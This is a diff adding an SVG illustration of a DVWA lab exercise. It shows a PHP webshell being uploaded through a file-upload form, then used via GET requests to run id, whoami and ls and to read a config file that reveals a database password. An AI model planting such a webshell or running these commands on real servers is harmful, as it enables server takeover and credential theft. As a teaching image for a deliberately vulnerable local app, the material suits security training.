@@ -1,0 +1,67 @@
+<svg viewBox="0 0 780 460" xmlns="http://www.w3.org/2000/svg" font-family="'Courier New', monospace">
+  <!-- Browser window -->
+  <rect width="780" height="460" rx="10" fill="#e8eaf0"/>
+  <rect width="780" height="38" rx="10" fill="#dee1e6"/>
+  <rect y="22" width="780" height="16" fill="#dee1e6"/>
+  <circle cx="20" cy="19" r="6" fill="#ff5f57"/>
+  <circle cx="40" cy="19" r="6" fill="#febc2e"/>
+  <circle cx="60" cy="19" r="6" fill="#28c840"/>
+
+  <!-- Address bar -->
+  <rect x="80" y="8" width="620" height="22" rx="11" fill="#fff"/>
+  <text x="96" y="23" fill="#888" font-size="12" font-family="sans-serif">localhost/dvwa/hackable/uploads/</text>
+  <text x="360" y="23" fill="#d32f2f" font-size="12" font-family="sans-serif" font-weight="bold">shell.php</text>
+
+  <!-- Page background -->
+  <rect x="0" y="38" width="780" height="422" fill="#f5f5f5"/>
+
+  <!-- Left panel: Upload form -->
+  <rect x="20" y="52" width="360" height="260" rx="6" fill="white" stroke="#e0e0e0" stroke-width="1"/>
+  <rect x="20" y="52" width="360" height="36" rx="6" fill="#c62828"/>
+  <rect x="20" y="70" width="360" height="18" fill="#c62828"/>
+  <text x="36" y="75" fill="white" font-size="13" font-family="sans-serif" font-weight="bold">File Upload — DVWA</text>
+
+  <text x="36" y="110" fill="#333" font-size="12" font-family="sans-serif">Upload a file:</text>
+  <rect x="36" y="120" width="250" height="26" rx="3" fill="#f5f5f5" stroke="#bbb" stroke-width="1"/>
+  <text x="46" y="137" fill="#d32f2f" font-size="11" font-weight="bold">shell.php</text>
+  <rect x="296" y="120" width="70" height="26" rx="3" fill="#1565c0"/>
+  <text x="317" y="137" fill="white" font-size="11" font-family="sans-serif" text-anchor="middle">Upload</text>
+
+  <!-- File content preview -->
+  <rect x="36" y="160" width="330" height="100" rx="4" fill="#1a1a2a"/>
+  <text x="48" y="178" fill="#888" font-size="10"># shell.php — PHP Webshell</text>
+  <text x="48" y="194" fill="#79c0ff" font-size="11">&lt;?php</text>
+  <text x="48" y="210" fill="#ff7b72" font-size="11">  if(isset($_GET['cmd'])) {</text>
+  <text x="48" y="226" fill="#c9d1d9" font-size="11">    system($_GET['cmd']);</text>
+  <text x="48" y="242" fill="#ff7b72" font-size="11">  }</text>
+  <text x="48" y="258" fill="#79c0ff" font-size="11">?&gt;</text>
+
+  <!-- Success message -->
+  <rect x="36" y="275" width="330" height="24" rx="4" fill="#e8f5e9"/>
+  <text x="48" y="291" fill="#2e7d32" font-size="12" font-family="sans-serif" font-weight="bold">✔ ../../hackable/uploads/shell.php succesfully uploaded!</text>
+
+  <!-- Right panel: Shell access -->
+  <rect x="400" y="52" width="360" height="260" rx="6" fill="#0d1117"/>
+  <rect x="400" y="52" width="360" height="28" rx="6" fill="#161b22"/>
+  <rect x="400" y="68" width="360" height="12" fill="#161b22"/>
+  <text x="416" y="70" fill="#3fb950" font-size="11" font-family="sans-serif">Shell Access via Uploaded Webshell</text>
+
+  <text x="416" y="104" fill="#8b949e" font-size="11">GET /dvwa/hackable/uploads/shell.php?cmd=id</text>
+  <text x="416" y="124" fill="#3fb950" font-size="12" font-weight="bold">uid=33(www-data) gid=33(www-data) groups=33</text>
+
+  <text x="416" y="148" fill="#8b949e" font-size="11">GET /dvwa/hackable/uploads/shell.php?cmd=whoami</text>
+  <text x="416" y="168" fill="#3fb950" font-size="12" font-weight="bold">www-data</text>
+
+  <text x="416" y="192" fill="#8b949e" font-size="11">GET /dvwa/hackable/uploads/shell.php?cmd=ls /var/www</text>
+  <text x="416" y="212" fill="#3fb950" font-size="12" font-weight="bold">html  dvwa  config  uploads</text>
+
+  <text x="416" y="236" fill="#8b949e" font-size="11">GET .../shell.php?cmd=cat /var/www/dvwa/config/config.inc.php</text>
+  <text x="416" y="256" fill="#ff7b72" font-size="12" font-weight="bold">db_password = 'p@ssw0rd'</text>
+  <text x="416" y="274" fill="#ff7b72" font-size="12" font-weight="bold">db_user = 'dvwa'</text>
+
+  <!-- Bottom annotation -->
+  <rect x="20" y="330" width="740" height="60" rx="4" fill="#fff3e0" stroke="#f57c00" stroke-width="1"/>
+  <text x="36" y="352" fill="#e65100" font-size="12" font-family="sans-serif" font-weight="bold">⚠ File Upload + Remote Code Execution Confirmed</text>
+  <text x="36" y="370" fill="#bf360c" font-size="11" font-family="sans-serif">PHP webshell uploaded successfully — RCE via browser-accessible URL</text>
+  <text x="36" y="386" fill="#6c7086" font-size="11" font-family="sans-serif">OWASP Risk: A04 — Insecure Design | Impact: Full server takeover, data exfiltration</text>
+</svg>
